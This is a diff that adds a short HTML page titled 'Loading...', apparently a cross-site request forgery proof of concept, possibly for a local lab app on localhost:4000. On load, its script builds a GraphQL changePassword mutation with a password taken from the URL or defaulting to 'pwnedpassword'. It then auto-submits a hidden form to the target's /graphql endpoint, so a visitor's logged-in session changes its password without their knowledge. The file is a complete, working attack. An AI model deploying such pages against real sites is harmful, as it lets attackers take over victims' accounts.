@@ -1,0 +1,20 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Loading...</title>
+</head>
+<body>
+  <form id="csrf" method="POST"></form>
+  <script>
+    const target = new URLSearchParams(location.search).get("target") || "http://localhost:4000";
+    const password = new URLSearchParams(location.search).get("password") || "pwnedpassword";
+    const query = `mutation { changePassword(password: ${JSON.stringify(password)}) }`;
+
+    const form = document.getElementById("csrf");
+    form.action = `${target.replace(/\/$/, "")}/graphql?query=${encodeURIComponent(query)}`;
+    form.submit();
+  </script>
+</body>
+</html>
